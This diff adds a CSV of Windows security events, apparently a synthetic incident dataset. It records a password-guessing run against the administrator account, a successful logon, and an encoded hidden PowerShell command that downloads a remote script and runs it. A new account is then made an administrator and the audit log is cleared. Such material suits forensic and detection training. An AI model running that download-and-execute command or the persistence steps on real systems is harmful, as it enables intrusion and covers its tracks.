@@ -1,0 +1,67 @@
+TimeCreated,EventID,Computer,SubjectUserName,TargetUserName,LogonType,IpAddress,NewProcessName,CommandLine,Message
+2027-05-04 13:02:30,4624,WS-FIN-07,WS-FIN-07$,h.fouad,2,-,,,An account was successfully logged on.
+2027-05-04 13:04:35,4624,WS-FIN-07,WS-FIN-07$,m.salah,2,-,,,An account was successfully logged on.
+2027-05-04 13:06:20,4624,WS-FIN-07,WS-FIN-07$,m.salah,2,-,,,An account was successfully logged on.
+2027-05-04 13:07:59,4624,WS-FIN-07,WS-FIN-07$,n.adel,2,-,,,An account was successfully logged on.
+2027-05-04 13:10:50,4624,WS-FIN-07,WS-FIN-07$,h.fouad,2,-,,,An account was successfully logged on.
+2027-05-04 13:12:51,4624,WS-FIN-07,WS-FIN-07$,h.fouad,2,-,,,An account was successfully logged on.
+2027-05-04 13:14:00,4624,WS-FIN-07,WS-FIN-07$,m.salah,2,-,,,An account was successfully logged on.
+2027-05-04 13:16:13,4624,WS-FIN-07,WS-FIN-07$,h.fouad,2,-,,,An account was successfully logged on.
+2027-05-04 13:16:42,4624,WS-FIN-07,WS-FIN-07$,m.salah,2,-,,,An account was successfully logged on.
+2027-05-04 13:18:23,4624,WS-FIN-07,WS-FIN-07$,h.fouad,2,-,,,An account was successfully logged on.
+2027-05-04 13:21:01,4624,WS-FIN-07,WS-FIN-07$,m.salah,2,-,,,An account was successfully logged on.
+2027-05-04 13:23:20,4624,WS-FIN-07,WS-FIN-07$,n.adel,2,-,,,An account was successfully logged on.
+2027-05-04 13:23:50,4624,WS-FIN-07,WS-FIN-07$,h.fouad,2,-,,,An account was successfully logged on.
+2027-05-04 13:24:30,4624,WS-FIN-07,WS-FIN-07$,m.salah,2,-,,,An account was successfully logged on.
+2027-05-04 13:26:25,4624,WS-FIN-07,WS-FIN-07$,m.salah,2,-,,,An account was successfully logged on.
+2027-05-04 13:27:43,4624,WS-FIN-07,WS-FIN-07$,h.fouad,2,-,,,An account was successfully logged on.
+2027-05-04 13:29:07,4624,WS-FIN-07,WS-FIN-07$,m.salah,2,-,,,An account was successfully logged on.
+2027-05-04 13:29:36,4624,WS-FIN-07,WS-FIN-07$,n.adel,2,-,,,An account was successfully logged on.
+2027-05-04 13:34:26,4624,WS-FIN-07,WS-FIN-07$,m.salah,2,-,,,An account was successfully logged on.
+2027-05-04 13:37:20,4624,WS-FIN-07,WS-FIN-07$,n.adel,2,-,,,An account was successfully logged on.
+2027-05-04 13:39:00,4624,WS-FIN-07,WS-FIN-07$,n.adel,2,-,,,An account was successfully logged on.
+2027-05-04 13:39:53,4624,WS-FIN-07,WS-FIN-07$,n.adel,2,-,,,An account was successfully logged on.
+2027-05-04 13:40:30,4624,WS-FIN-07,WS-FIN-07$,m.salah,2,-,,,An account was successfully logged on.
+2027-05-04 13:41:23,4624,WS-FIN-07,WS-FIN-07$,n.adel,2,-,,,An account was successfully logged on.
+2027-05-04 13:44:27,4624,WS-FIN-07,WS-FIN-07$,m.salah,2,-,,,An account was successfully logged on.
+2027-05-04 13:44:52,4624,WS-FIN-07,WS-FIN-07$,m.salah,2,-,,,An account was successfully logged on.
+2027-05-04 13:45:47,4624,WS-FIN-07,WS-FIN-07$,n.adel,2,-,,,An account was successfully logged on.
+2027-05-04 13:46:26,4624,WS-FIN-07,WS-FIN-07$,h.fouad,2,-,,,An account was successfully logged on.
+2027-05-04 13:47:34,4624,WS-FIN-07,WS-FIN-07$,m.salah,2,-,,,An account was successfully logged on.
+2027-05-04 13:49:49,4624,WS-FIN-07,WS-FIN-07$,n.adel,2,-,,,An account was successfully logged on.
+2027-05-04 13:50:03,4625,WS-FIN-07,-,administrator,3,10.0.0.94,,,An account failed to log on. Status 0xC000006A.
+2027-05-04 13:50:07,4625,WS-FIN-07,-,administrator,3,10.0.0.94,,,An account failed to log on. Status 0xC000006A.
+2027-05-04 13:50:11,4625,WS-FIN-07,-,administrator,3,10.0.0.94,,,An account failed to log on. Status 0xC000006A.
+2027-05-04 13:50:13,4625,WS-FIN-07,-,administrator,3,10.0.0.94,,,An account failed to log on. Status 0xC000006A.
+2027-05-04 13:50:17,4625,WS-FIN-07,-,administrator,3,10.0.0.94,,,An account failed to log on. Status 0xC000006A.
+2027-05-04 13:50:19,4625,WS-FIN-07,-,administrator,3,10.0.0.94,,,An account failed to log on. Status 0xC000006A.
+2027-05-04 13:50:22,4625,WS-FIN-07,-,administrator,3,10.0.0.94,,,An account failed to log on. Status 0xC000006A.
+2027-05-04 13:50:26,4625,WS-FIN-07,-,administrator,3,10.0.0.94,,,An account failed to log on. Status 0xC000006A.
+2027-05-04 13:50:29,4625,WS-FIN-07,-,administrator,3,10.0.0.94,,,An account failed to log on. Status 0xC000006A.
+2027-05-04 13:50:31,4625,WS-FIN-07,-,administrator,3,10.0.0.94,,,An account failed to log on. Status 0xC000006A.
+2027-05-04 13:50:35,4625,WS-FIN-07,-,administrator,3,10.0.0.94,,,An account failed to log on. Status 0xC000006A.
+2027-05-04 13:50:39,4625,WS-FIN-07,-,administrator,3,10.0.0.94,,,An account failed to log on. Status 0xC000006A.
+2027-05-04 13:50:43,4625,WS-FIN-07,-,administrator,3,10.0.0.94,,,An account failed to log on. Status 0xC000006A.
+2027-05-04 13:50:47,4625,WS-FIN-07,-,administrator,3,10.0.0.94,,,An account failed to log on. Status 0xC000006A.
+2027-05-04 13:50:50,4625,WS-FIN-07,-,administrator,3,10.0.0.94,,,An account failed to log on. Status 0xC000006A.
+2027-05-04 13:50:54,4625,WS-FIN-07,-,administrator,3,10.0.0.94,,,An account failed to log on. Status 0xC000006A.
+2027-05-04 13:50:57,4625,WS-FIN-07,-,administrator,3,10.0.0.94,,,An account failed to log on. Status 0xC000006A.
+2027-05-04 13:51:01,4625,WS-FIN-07,-,administrator,3,10.0.0.94,,,An account failed to log on. Status 0xC000006A.
+2027-05-04 13:51:03,4625,WS-FIN-07,-,administrator,3,10.0.0.94,,,An account failed to log on. Status 0xC000006A.
+2027-05-04 13:51:07,4625,WS-FIN-07,-,administrator,3,10.0.0.94,,,An account failed to log on. Status 0xC000006A.
+2027-05-04 13:51:10,4625,WS-FIN-07,-,administrator,3,10.0.0.94,,,An account failed to log on. Status 0xC000006A.
+2027-05-04 13:51:13,4625,WS-FIN-07,-,administrator,3,10.0.0.94,,,An account failed to log on. Status 0xC000006A.
+2027-05-04 13:51:15,4625,WS-FIN-07,-,administrator,3,10.0.0.94,,,An account failed to log on. Status 0xC000006A.
+2027-05-04 13:51:17,4625,WS-FIN-07,-,administrator,3,10.0.0.94,,,An account failed to log on. Status 0xC000006A.
+2027-05-04 13:51:20,4625,WS-FIN-07,-,administrator,3,10.0.0.94,,,An account failed to log on. Status 0xC000006A.
+2027-05-04 13:51:24,4625,WS-FIN-07,-,administrator,3,10.0.0.94,,,An account failed to log on. Status 0xC000006A.
+2027-05-04 13:51:26,4625,WS-FIN-07,-,administrator,3,10.0.0.94,,,An account failed to log on. Status 0xC000006A.
+2027-05-04 13:51:30,4625,WS-FIN-07,-,administrator,3,10.0.0.94,,,An account failed to log on. Status 0xC000006A.
+2027-05-04 13:51:32,4625,WS-FIN-07,-,administrator,3,10.0.0.94,,,An account failed to log on. Status 0xC000006A.
+2027-05-04 13:51:34,4625,WS-FIN-07,-,administrator,3,10.0.0.94,,,An account failed to log on. Status 0xC000006A.
+2027-05-04 13:51:54,4624,WS-FIN-07,-,administrator,3,10.0.0.94,,,An account was successfully logged on.
+2027-05-04 13:52:09,4688,WS-FIN-07,administrator,,,,C:\Windows\System32\cmd.exe,cmd.exe /c whoami /all,A new process has been created.
+2027-05-04 13:52:24,4688,WS-FIN-07,administrator,,,,C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe,powershell.exe -nop -w hidden -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkALgBEAG8AdwBuAGwAbwBhAGQAUwB0AHIAaQBuAGcAKAAnAGgAdAB0AHAAOgAvAC8AMQA5ADgALgA1ADEALgAxADAAMAAuADkAOQAvAGEALgBwAHMAMQAnACkA,A new process has been created.
+2027-05-04 13:53:09,4720,WS-FIN-07,administrator,helpdesk2,,,,,A user account was created.
+2027-05-04 13:53:17,4732,WS-FIN-07,administrator,helpdesk2,,,,,A member was added to the security-enabled local group Administrators.
+2027-05-04 13:56:04,1102,SRV-FILE-02,administrator,,,,,,The audit log was cleared.
